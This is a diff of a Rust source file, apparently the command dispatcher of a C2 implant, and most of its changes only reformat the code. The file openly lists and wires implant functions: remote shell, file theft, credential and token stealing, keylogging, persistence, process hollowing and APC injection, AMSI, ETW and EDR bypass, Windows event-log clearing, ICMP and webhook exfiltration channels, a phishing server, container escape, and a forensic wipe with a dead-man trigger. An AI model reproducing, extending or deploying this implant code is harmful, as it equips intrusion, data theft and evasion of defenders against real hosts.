@@ -27,46 +27,134 @@ pub const MAX_OUTPUT: usize = 900 * 1024; // stay below the 1 MiB frame limit
 /// "cat" must not be told that the host cannot read a file.
 pub fn capabilities() -> Vec<&'static str> {
     vec![
-        "shell", "exec", "sysinfo", "recon", "pwd", "cwd", "ls", "tail", "hash",
-        "download", "cat", "upload", "ps", "proc.kill", "sleep", "exit", "kill",
-        "ping", "tunnel", "p2p", "bof", "ext", "inject", "creds", "token",
-        "privesc", "persist", "unpersist", "persist.list", "persist.verify",
-        "persist.migrate", "persist.health", "update", "registry", "screenshot",
-        "process.suspend", "process.resume", "process.token",
-        "clipboard", "keylog", "keylog.file", "triage", "find", "netinfo",
-        "session.open", "session.input", "session.close", "vpn", "scan",
-        "resolve", "env", "touch", "evade.report", "evade.posture",
-        "evade.profile", "evade.shape", "evade.killswitch", "hygiene.memory",
-        "hygiene.process", "wmi.exec", "smb.exec", "winrm.exec", "dcom.exec",
-        "ldap.query", "ssh.exec",
+        "shell",
+        "exec",
+        "sysinfo",
+        "recon",
+        "pwd",
+        "cwd",
+        "ls",
+        "tail",
+        "hash",
+        "download",
+        "cat",
+        "upload",
+        "ps",
+        "proc.kill",
+        "sleep",
+        "exit",
+        "kill",
+        "ping",
+        "tunnel",
+        "p2p",
+        "bof",
+        "ext",
+        "inject",
+        "creds",
+        "token",
+        "privesc",
+        "persist",
+        "unpersist",
+        "persist.list",
+        "persist.verify",
+        "persist.migrate",
+        "persist.health",
+        "update",
+        "registry",
+        "screenshot",
+        "process.suspend",
+        "process.resume",
+        "process.token",
+        "clipboard",
+        "keylog",
+        "keylog.file",
+        "triage",
+        "find",
+        "netinfo",
+        "session.open",
+        "session.input",
+        "session.close",
+        "vpn",
+        "scan",
+        "resolve",
+        "env",
+        "touch",
+        "evade.report",
+        "evade.posture",
+        "evade.profile",
+        "evade.shape",
+        "evade.killswitch",
+        "hygiene.memory",
+        "hygiene.process",
+        "wmi.exec",
+        "smb.exec",
+        "winrm.exec",
+        "dcom.exec",
+        "ldap.query",
+        "ssh.exec",
         // AI Agent: post-exploitation suggestions.
-        "ai.analyze", "ai.suggest",
+        "ai.analyze",
+        "ai.suggest",
         // Syscall: direct kernel syscalls for EDR bypass (Windows).
-        "syscall.resolve", "syscall.list", "syscall.execute", "syscall.stub", "syscall.cache",
+        "syscall.resolve",
+        "syscall.list",
+        "syscall.execute",
+        "syscall.stub",
+        "syscall.cache",
         // ADCS: certificate template vulnerability detection (ESC1-ESC11).
-        "adcs.scan", "adcs.status",
+        "adcs.scan",
+        "adcs.status",
         // EventLog: Windows event log manipulation.
-        "eventlog.clear", "eventlog.clear_all", "eventlog.clear_by_source", "eventlog.clear_before_time",
-        "eventlog.delete_by_id", "eventlog.delete_by_ids", "eventlog.list", "eventlog.stats", "eventlog.status",
+        "eventlog.clear",
+        "eventlog.clear_all",
+        "eventlog.clear_by_source",
+        "eventlog.clear_before_time",
+        "eventlog.delete_by_id",
+        "eventlog.delete_by_ids",
+        "eventlog.list",
+        "eventlog.stats",
+        "eventlog.status",
         // ICMP Tunnel: ICMP-based data exfiltration.
-        "icmp.send", "icmp.recv", "icmp.status", "icmp.heartbeat", "icmp.session",
+        "icmp.send",
+        "icmp.recv",
+        "icmp.status",
+        "icmp.heartbeat",
+        "icmp.session",
         // Cloud & Container Escape: metadata SSRF, Docker/K8s vectors.
-        "cloud.scan", "cloud.metadata", "container.escape", "cicd.supplychain",
+        "cloud.scan",
+        "cloud.metadata",
+        "container.escape",
+        "cicd.supplychain",
         // LOTL / Phishing C2: third-party webhook channels and phishing server.
-        "lotl.slack", "lotl.discord", "lotl.telegram", "lotl.status", "lotl.beacon", "lotl.rotate", "phish.server",
+        "lotl.slack",
+        "lotl.discord",
+        "lotl.telegram",
+        "lotl.status",
+        "lotl.beacon",
+        "lotl.rotate",
+        "phish.server",
         // Hardware Payload: BadUSB, Rubber Ducky, Wi-Fi Pineapple.
-        "hardware.ducky", "hardware.wifipineapple", "hardware.generate", "hardware.compile", "hardware.obfuscate",
+        "hardware.ducky",
+        "hardware.wifipineapple",
+        "hardware.generate",
+        "hardware.compile",
+        "hardware.obfuscate",
         // The reconnaissance of the profiles, the map of the domain and the
         // suggestions that follow from the findings.
-        "recon.suggest", "domain.map",
+        "recon.suggest",
+        "domain.map",
         // The loaders of the module ecosystem and the crypto the scripts
         // and the webassembly modules use.  A module that declares one of
         // them is only pushed to a host that has it.
-        "wasm", "script", "shellcode", "crypto",
+        "wasm",
+        "script",
+        "shellcode",
+        "crypto",
         // The hunt: the indicators of the team, looked for on this host.
         "hunt.scan",
         // The tripwires: the canaries of the team, planted and looked at.
-        "canary.plant", "canary.check",
+        "canary.plant",
+        "canary.check",
         "baseline.look",
     ]
 }
@@ -90,10 +178,22 @@ pub struct Outcome {
 
 impl Outcome {
     pub fn ok(out: Vec<u8>) -> Self {
-        Outcome { code: 0, out, err: String::new(), extra: Vec::new(), chunks: Vec::new() }
+        Outcome {
+            code: 0,
+            out,
+            err: String::new(),
+            extra: Vec::new(),
+            chunks: Vec::new(),
+        }
     }
     pub fn err(code: i64, msg: impl Into<String>) -> Self {
-        Outcome { code, out: Vec::new(), err: msg.into(), extra: Vec::new(), chunks: Vec::new() }
+        Outcome {
+            code,
+            out: Vec::new(),
+            err: msg.into(),
+            extra: Vec::new(),
+            chunks: Vec::new(),
+        }
     }
     /// Attach a metadata field to the result.
     pub fn with(mut self, key: &'static str, value: Value) -> Self {
@@ -130,8 +230,8 @@ fn attested_answer(
             // agent, so the operator keeps a proof of what the implant
             // removed even when the host is gone.
             let attest = crate::crypto::hmac_sha256(&ctx.psk, &attest_input(&bytes));
-            let mut outcome = Outcome::ok(bytes)
-                .with("attest", upk::s(&crate::config::hex_encode(&attest)));
+            let mut outcome =
+                Outcome::ok(bytes).with("attest", upk::s(&crate::config::hex_encode(&attest)));
             for (key, value) in extra {
                 outcome = outcome.with(key, value);
             }
@@ -311,8 +411,19 @@ pub fn shell(cmd: &str, timeout_secs: u64) -> Outcome {
         };
     }
 
-    let code = child.wait().ok().and_then(|s| s.code()).map(|c| c as i64).unwrap_or(0);
-    Outcome { code, out: truncate(out), err: String::new(), extra: Vec::new(), chunks: Vec::new() }
+    let code = child
+        .wait()
+        .ok()
+        .and_then(|s| s.code())
+        .map(|c| c as i64)
+        .unwrap_or(0);
+    Outcome {
+        code,
+        out: truncate(out),
+        err: String::new(),
+        extra: Vec::new(),
+        chunks: Vec::new(),
+    }
 }
 
 /// Read one chunk of a file.
@@ -335,7 +446,10 @@ pub fn download(path: &str, offset: u64, limit: u64) -> Outcome {
     }
     let total = meta.len();
     if offset > total {
-        return Outcome::err(1, format!("download {path}: offset {offset} past end ({total})"));
+        return Outcome::err(
+            1,
+            format!("download {path}: offset {offset} past end ({total})"),
+        );
     }
     let mut file = match std::fs::File::open(path) {
         Ok(f) => f,
@@ -517,18 +631,21 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
                     .map(|path| {
                         upk::map(vec![
                             ("text", upk::s(&path.text())),
-                            ("steps", upk::arr(
-                                path.steps
-                                    .iter()
-                                    .map(|step| {
-                                        upk::map(vec![
-                                            ("kind", upk::s(&step.kind)),
-                                            ("source", upk::s(&step.source)),
-                                            ("target", upk::s(&step.target)),
-                                        ])
-                                    })
-                                    .collect(),
-                            )),
+                            (
+                                "steps",
+                                upk::arr(
+                                    path.steps
+                                        .iter()
+                                        .map(|step| {
+                                            upk::map(vec![
+                                                ("kind", upk::s(&step.kind)),
+                                                ("source", upk::s(&step.source)),
+                                                ("target", upk::s(&step.target)),
+                                            ])
+                                        })
+                                        .collect(),
+                                ),
+                            ),
                         ])
                     })
                     .collect(),
@@ -576,9 +693,7 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
                     }
                     rows.sort();
                     for (kind, size, modified, mode, name) in rows {
-                        out.push_str(&format!(
-                            "{kind} {mode} {size:>12} {modified} {name}\n"
-                        ));
+                        out.push_str(&format!("{kind} {mode} {size:>12} {modified} {name}\n"));
                     }
                     Outcome::ok(out.into_bytes())
                 }
@@ -853,13 +968,11 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         // The senses of the phone are the job of the phone implant: a
         // desktop has no radio, no camera and no address book, and it
         // says so instead of pretending that nothing happened.
-        "gps.locate" | "wifi.dump" | "bluetooth.scan" | "contacts.dump" => {
-            Outcome::err(
-                2,
-                "the senses of the phone need the phone implant; the saved networks of the \
+        "gps.locate" | "wifi.dump" | "bluetooth.scan" | "contacts.dump" => Outcome::err(
+            2,
+            "the senses of the phone need the phone implant; the saved networks of the \
                  desktop are wifi.profiles",
-            )
-        }
+        ),
         "sms.dump" | "call.logs" | "emulator.detect" => {
             Outcome::err(2, "the senses of the phone need the phone implant")
         }
@@ -869,9 +982,10 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
             Outcome::err(2, "the watchers of the phone need the phone implant")
         }
         // The ears and the eyes of a phone are the phone implant's work.
-        "media.mic" | "media.camera" | "live.screen" | "ui.stream" => {
-            Outcome::err(2, "the ears and the eyes of the phone need the phone implant")
-        }
+        "media.mic" | "media.camera" | "live.screen" | "ui.stream" => Outcome::err(
+            2,
+            "the ears and the eyes of the phone need the phone implant",
+        ),
         // The false screen, the databases of the applications and the end
         // of the engagement on a phone are all the work of the phone
         // implant.
@@ -889,13 +1003,16 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
             let bytes: u64 = findings.iter().map(|f| f.size).sum();
             // Every report of the wipe is signed: the survey is a report
             // too, and the operator keeps the proof of what was there.
-            attested_answer(ctx, Ok((
-                crate::forensics::survey_report(&findings),
-                vec![
-                    ("wipe_artifacts", upk::u(present)),
-                    ("wipe_bytes", upk::u(bytes)),
-                ],
-            )))
+            attested_answer(
+                ctx,
+                Ok((
+                    crate::forensics::survey_report(&findings),
+                    vec![
+                        ("wipe_artifacts", upk::u(present)),
+                        ("wipe_bytes", upk::u(bytes)),
+                    ],
+                )),
+            )
         }
         "wipe.run" => attested_answer(ctx, crate::forensics::wipe(ctx, args)),
         "wipe.verify" => attested_answer(ctx, crate::forensics::verify(ctx, args)),
@@ -904,36 +1021,45 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "inject.hollow" => {
             let target = args.u64_or("target", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::hollow(target, payload.as_bytes()).map(|r| (r.text(), vec![])))
-        },
+            attested_answer(
+                ctx,
+                crate::migrate::hollow(target, payload.as_bytes()).map(|r| (r.text(), vec![])),
+            )
+        }
         #[cfg(windows)]
         "inject.hijack" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::hijack(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
-        },
+            attested_answer(
+                ctx,
+                crate::migrate::hijack(thread, payload.as_bytes()).map(|r| (r.text(), vec![])),
+            )
+        }
         #[cfg(windows)]
         "inject.apc" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::apc(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
-        },
+            attested_answer(
+                ctx,
+                crate::migrate::apc(thread, payload.as_bytes()).map(|r| (r.text(), vec![])),
+            )
+        }
         // ---- process manipulation -------------------------------------------
         #[cfg(windows)]
         "process.suspend" => {
             let pid = args.u64_or("pid", 0) as u32;
             attested_answer(ctx, crate::proc::suspend(pid).map(|s| (s, vec![])))
-        },
+        }
         #[cfg(windows)]
         "process.resume" => {
             let pid = args.u64_or("pid", 0) as u32;
             attested_answer(ctx, crate::proc::resume(pid).map(|s| (s, vec![])))
-        },
+        }
         #[cfg(windows)]
         "process.token" => {
             let pid = args.u64_or("pid", 0) as u32;
             attested_answer(ctx, crate::proc::steal_token(pid).map(|s| (s, vec![])))
-        },
+        }
         "evasion.amsi" => attested_answer(ctx, crate::evasion::amsi_bypass().map(|s| (s, vec![]))),
         "evasion.etw" => attested_answer(ctx, crate::evasion::etw_bypass().map(|s| (s, vec![]))),
         // ---- AI Agent -------------------------------------------------------
@@ -949,11 +1075,21 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "adcs.status" => attested_answer(ctx, crate::adcs::adcs_status_task(args)),
         // EventLog: Windows event log manipulation.
         "eventlog.clear" => attested_answer(ctx, crate::eventlog::eventlog_clear_task(args)),
-        "eventlog.clear_all" => attested_answer(ctx, crate::eventlog::eventlog_clear_all_task(args)),
-        "eventlog.clear_by_source" => attested_answer(ctx, crate::eventlog::eventlog_clear_by_source_task(args)),
-        "eventlog.clear_before_time" => attested_answer(ctx, crate::eventlog::eventlog_clear_before_time_task(args)),
-        "eventlog.delete_by_id" => attested_answer(ctx, crate::eventlog::eventlog_delete_by_id_task(args)),
-        "eventlog.delete_by_ids" => attested_answer(ctx, crate::eventlog::eventlog_delete_by_ids_task(args)),
+        "eventlog.clear_all" => {
+            attested_answer(ctx, crate::eventlog::eventlog_clear_all_task(args))
+        }
+        "eventlog.clear_by_source" => {
+            attested_answer(ctx, crate::eventlog::eventlog_clear_by_source_task(args))
+        }
+        "eventlog.clear_before_time" => {
+            attested_answer(ctx, crate::eventlog::eventlog_clear_before_time_task(args))
+        }
+        "eventlog.delete_by_id" => {
+            attested_answer(ctx, crate::eventlog::eventlog_delete_by_id_task(args))
+        }
+        "eventlog.delete_by_ids" => {
+            attested_answer(ctx, crate::eventlog::eventlog_delete_by_ids_task(args))
+        }
         "eventlog.list" => attested_answer(ctx, crate::eventlog::eventlog_list_task(args)),
         "eventlog.stats" => attested_answer(ctx, crate::eventlog::eventlog_stats_task(args)),
         "eventlog.status" => attested_answer(ctx, crate::eventlog::eventlog_status_task(args)),
@@ -966,8 +1102,12 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         // ---- Cloud & Container Escape ---------------------------------------
         "cloud.scan" => attested_answer(ctx, crate::cloud_escape::cloud_scan_task(args)),
         "cloud.metadata" => attested_answer(ctx, crate::cloud_escape::cloud_metadata_task(args)),
-        "cicd.supplychain" => attested_answer(ctx, crate::cloud_escape::cicd_supplychain_task(args)),
-        "container.escape" => attested_answer(ctx, crate::cloud_escape::container_escape_task(args)),
+        "cicd.supplychain" => {
+            attested_answer(ctx, crate::cloud_escape::cicd_supplychain_task(args))
+        }
+        "container.escape" => {
+            attested_answer(ctx, crate::cloud_escape::container_escape_task(args))
+        }
         // ---- LOTL / Phishing C2 ---------------------------------------------
         "lotl.slack" => attested_answer(ctx, crate::lotl_stager::lotl_slack(args)),
         "lotl.discord" => attested_answer(ctx, crate::lotl_stager::lotl_discord(args)),
@@ -978,16 +1118,26 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "phish.server" => attested_answer(ctx, crate::lotl_stager::phish_server(args)),
         // ---- Hardware Payload -----------------------------------------------
         "hardware.ducky" => attested_answer(ctx, crate::hardware_payload::hardware_ducky(args)),
-        "hardware.wifipineapple" => attested_answer(ctx, crate::hardware_payload::hardware_wifipineapple(args)),
-        "hardware.generate" => attested_answer(ctx, crate::hardware_payload::hardware_generate(args)),
-        "hardware.compile" => attested_answer(ctx, crate::hardware_payload::hardware_compile_task(args)),
-        "hardware.obfuscate" => attested_answer(ctx, crate::hardware_payload::hardware_obfuscate_task(args)),
+        "hardware.wifipineapple" => {
+            attested_answer(ctx, crate::hardware_payload::hardware_wifipineapple(args))
+        }
+        "hardware.generate" => {
+            attested_answer(ctx, crate::hardware_payload::hardware_generate(args))
+        }
+        "hardware.compile" => {
+            attested_answer(ctx, crate::hardware_payload::hardware_compile_task(args))
+        }
+        "hardware.obfuscate" => {
+            attested_answer(ctx, crate::hardware_payload::hardware_obfuscate_task(args))
+        }
         "forensics.report" => attested_answer(ctx, crate::forensics::surface(ctx, args)),
         "forensics.timeline" => attested_answer(ctx, crate::forensics::timeline(ctx, args)),
         "decommission" => attested_answer(ctx, crate::forensics::decommission(ctx, args)),
         "wipe.deadman" => attested_answer(ctx, crate::forensics::deadman_arm(ctx, args)),
         "wipe.deadman.status" => attested_answer(ctx, crate::forensics::deadman_status(ctx, args)),
-        "wipe.deadman.trigger" => attested_answer(ctx, crate::forensics::deadman_trigger(ctx, args)),
+        "wipe.deadman.trigger" => {
+            attested_answer(ctx, crate::forensics::deadman_trigger(ctx, args))
+        }
         "wipe.all" => attested_answer(ctx, crate::forensics::wipe_all(ctx, args)),
         // The hunt: the indicators of the team, looked for on this host.
         // The hunt never changes the host: it reads, it reports, and the
@@ -1023,7 +1173,8 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         ) {
             Ok(frames) => {
                 let total = frames.len() as u64;
-                let mut outcome = Outcome::ok(format!("screen.stream: {total} frames\n").into_bytes());
+                let mut outcome =
+                    Outcome::ok(format!("screen.stream: {total} frames\n").into_bytes());
                 outcome.chunks = frames;
                 outcome.with("frames", upk::u(total))
             }
@@ -1081,9 +1232,7 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         // The key logger is started by the beacon itself: it streams the
         // keys while it runs, exactly like an interactive session does.
         "keylog" => Outcome::err(2, "the key logger is started by the beacon itself"),
-        "keylog.file" => {
-            Outcome::err(2, "the key logger is started by the beacon itself")
-        }
+        "keylog.file" => Outcome::err(2, "the key logger is started by the beacon itself"),
 
         // ---- files and the network --------------------------------------
         "triage" => {
@@ -1279,7 +1428,11 @@ fn expand_target(target: &str, cap: usize) -> Result<Vec<std::net::IpAddr>, Stri
         },
         None => 32,
     };
-    let mask: u32 = if bits == 0 { 0 } else { u32::MAX << (32 - bits) };
+    let mask: u32 = if bits == 0 {
+        0
+    } else {
+        u32::MAX << (32 - bits)
+    };
     let network = base & mask;
     let total: u64 = 1u64 << (32 - bits);
     let count = std::cmp::min(total, std::cmp::max(1, cap) as u64) as usize;
@@ -1314,7 +1467,11 @@ fn expand_target_v6(
         },
         None => 128,
     };
-    let mask: u128 = if bits == 0 { 0 } else { u128::MAX << (128 - bits) };
+    let mask: u128 = if bits == 0 {
+        0
+    } else {
+        u128::MAX << (128 - bits)
+    };
     let network = base & mask;
     let total: u128 = 1u128 << (128 - bits);
     let count = std::cmp::min(total, std::cmp::max(1, cap) as u128) as usize;
@@ -1464,9 +1621,15 @@ fn mode_of(path: &std::path::Path) -> String {
     let mode = meta.permissions().mode();
     // The nine bits of the mode, in the order `ls -l` shows them.
     let bits = [
-        (0o400, 'r'), (0o200, 'w'), (0o100, 'x'),
-        (0o040, 'r'), (0o020, 'w'), (0o010, 'x'),
-        (0o004, 'r'), (0o002, 'w'), (0o001, 'x'),
+        (0o400, 'r'),
+        (0o200, 'w'),
+        (0o100, 'x'),
+        (0o040, 'r'),
+        (0o020, 'w'),
+        (0o010, 'x'),
+        (0o004, 'r'),
+        (0o002, 'w'),
+        (0o001, 'x'),
     ];
     let mut out = String::new();
     for (bit, letter) in bits {
@@ -1682,12 +1845,11 @@ fn run_module_as(args: &Value, forced: Option<&str>) -> Outcome {
     };
     let caps: Vec<&str> = manifest.caps.iter().map(|cap| cap.as_str()).collect();
     let result = match format.as_str() {
-        "coff" | "bof" | "object" | "beacon-object-file" => {
-            crate::bof::run(&data, &module_args).map(|loaded| crate::post::Outcome {
+        "coff" | "bof" | "object" | "beacon-object-file" => crate::bof::run(&data, &module_args)
+            .map(|loaded| crate::post::Outcome {
                 report: format!("module {name} returned {}", loaded.code),
                 material: loaded.output,
-            })
-        }
+            }),
         "pe" | "mz" | "exe" | "dll" => crate::post::reflective_load(&data),
         "shellcode" | "sc" => {
             let encoded = crate::upk::encode(module_args_value).unwrap_or_default();
@@ -1711,7 +1873,9 @@ fn run_module_as(args: &Value, forced: Option<&str>) -> Outcome {
                 material: loaded.out,
             })
         }
-        other => Err(format!("the format {other} of the module is not one I know")),
+        other => Err(format!(
+            "the format {other} of the module is not one I know"
+        )),
     };
     match result {
         Ok(outcome) => {
@@ -1820,13 +1984,19 @@ fn migrate(ctx: &Context, args: &Value) -> Outcome {
         let path = match std::env::current_exe() {
             Ok(path) => path,
             Err(e) => {
-                return Outcome::err(1, format!("migrate: the implant does not know its own path: {e}"))
+                return Outcome::err(
+                    1,
+                    format!("migrate: the implant does not know its own path: {e}"),
+                )
             }
         };
         match std::fs::read(&path) {
             Ok(data) => plan.payload = data,
             Err(e) => {
-                return Outcome::err(1, format!("migrate: the implant could not read its own image: {e}"))
+                return Outcome::err(
+                    1,
+                    format!("migrate: the implant could not read its own image: {e}"),
+                )
             }
         }
     }
@@ -2013,7 +2183,13 @@ mod tests {
         let first = download(path.to_str().unwrap(), 0, 4);
         assert_eq!(first.code, 0);
         assert_eq!(&first.out[..], b"0123");
-        let eof = |o: &Outcome, key: &str| o.extra.iter().find(|(k, _)| *k == key).map(|(_, v)| v.clone()).unwrap();
+        let eof = |o: &Outcome, key: &str| {
+            o.extra
+                .iter()
+                .find(|(k, _)| *k == key)
+                .map(|(_, v)| v.clone())
+                .unwrap()
+        };
         assert!(matches!(eof(&first, "eof"), Value::Bool(false)));
         assert!(matches!(eof(&first, "total"), Value::Uint(10)));
 
@@ -2053,7 +2229,9 @@ mod tests {
             .find(|(k, _)| *k == "sha256")
             .map(|(_, v)| v.clone())
             .unwrap();
-        assert!(matches!(digest, Value::Str(ref s) if s == &crate::config::hex_encode(&crate::crypto::sha256(b"bb"))));
+        assert!(
+            matches!(digest, Value::Str(ref s) if s == &crate::config::hex_encode(&crate::crypto::sha256(b"bb")))
+        );
         let _ = std::fs::remove_file(&path);
     }
 
